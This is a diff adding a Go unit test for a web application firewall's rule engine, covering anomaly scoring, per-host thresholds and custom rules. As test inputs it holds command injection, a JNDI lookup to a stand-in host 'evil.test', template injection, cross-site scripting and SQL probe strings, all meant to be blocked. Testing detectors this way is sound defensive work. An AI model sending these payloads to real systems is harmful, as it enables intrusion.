@@ -216,3 +216,71 @@ func TestRateLimiterBoundedShardedLRU(t *testing.T) {
 		t.Fatalf("expected bounded limiter count <= 128, got %d", got)
 	}
 }
+
+func TestWAFRuleEngineScoringHeadersCustomRules(t *testing.T) {
+	guard := NewSecurityGuard(SecurityConfig{EnableWAF: true})
+
+	// 1. RCE / JNDI / SSTI signatures in URI & headers.
+	cases := []struct {
+		name     string
+		target   string
+		headers  map[string]string
+		wantRule string
+	}{
+		{name: "cmdi-uri", target: "http://app.example.com/run?cmd=x;whoami", wantRule: "waf-rce"},
+		{name: "jndi-header", target: "http://app.example.com/", headers: map[string]string{"Referer": "${jndi:ldap://evil.test/a}"}, wantRule: "waf-rce"},
+		{name: "ssti-uri", target: "http://app.example.com/render?name={{7*7}}", wantRule: "waf-ssti"},
+		{name: "xss-cookie-header", target: "http://app.example.com/", headers: map[string]string{"Cookie": "sess=<script>alert(1)</script>"}, wantRule: "waf-xss"},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			req := httptest.NewRequest(http.MethodGet, tc.target, nil)
+			req.RemoteAddr = "203.0.113.50:1000"
+			for k, v := range tc.headers {
+				req.Header.Set(k, v)
+			}
+			res := guard.InspectWithRule(req, nil)
+			if res.Allowed || res.RuleID != tc.wantRule {
+				t.Fatalf("expected block %s, got allowed=%v rule=%q", tc.wantRule, res.Allowed, res.RuleID)
+			}
+		})
+	}
+
+	// 2. Anomaly scoring: scanner UA (3) + sqli-probe (3) = 6 >= default threshold (5) -> blocked.
+	reqCombo := httptest.NewRequest(http.MethodGet, "http://app.example.com/items?q=select+id+from+users", nil)
+	reqCombo.RemoteAddr = "203.0.113.51:1000"
+	reqCombo.Header.Set("User-Agent", "sqlmap/1.8")
+	if res := guard.InspectWithRule(reqCombo, nil); res.Allowed {
+		t.Fatalf("expected combined anomaly score >= 5 to block")
+	}
+
+	// 3. Raising WAFScoreThreshold to 7 permits score 6, while adding a custom rule tips over threshold.
+	ruleHighThresh := &protocol.OriginRule{
+		Host:              "app.example.com",
+		WAFScoreThreshold: 7,
+	}
+	if res := guard.InspectWithRule(reqCombo, ruleHighThresh); !res.Allowed {
+		t.Fatalf("expected score 6 allowed when WAFScoreThreshold=7, got rule=%q", res.RuleID)
+	}
+
+	ruleCustom := &protocol.OriginRule{
+		Host:              "app.example.com",
+		WAFScoreThreshold: 7,
+		CustomWAFRules: []protocol.WAFRule{
+			{ID: "custom-admin-header", Targets: []string{"headers"}, Pattern: `(?i)x-bypass:\s*true`, Score: 2},
+		},
+	}
+	reqCombo.Header.Set("Referer", "x-bypass: true")
+	if res := guard.InspectWithRule(reqCombo, ruleCustom); res.Allowed || res.RuleID == "" {
+		t.Fatalf("expected custom rule to trigger block, got %+v", res)
+	}
+
+	// 4. Clean request passes cleanly.
+	reqClean := httptest.NewRequest(http.MethodGet, "http://app.example.com/products?id=42&sort=asc", nil)
+	reqClean.RemoteAddr = "203.0.113.52:1000"
+	reqClean.Header.Set("User-Agent", "Mozilla/5.0")
+	reqClean.Header.Set("Cookie", "theme=dark")
+	if res := guard.InspectWithRule(reqClean, ruleCustom); !res.Allowed {
+		t.Fatalf("expected clean request allowed, got rule=%q", res.RuleID)
+	}
+}
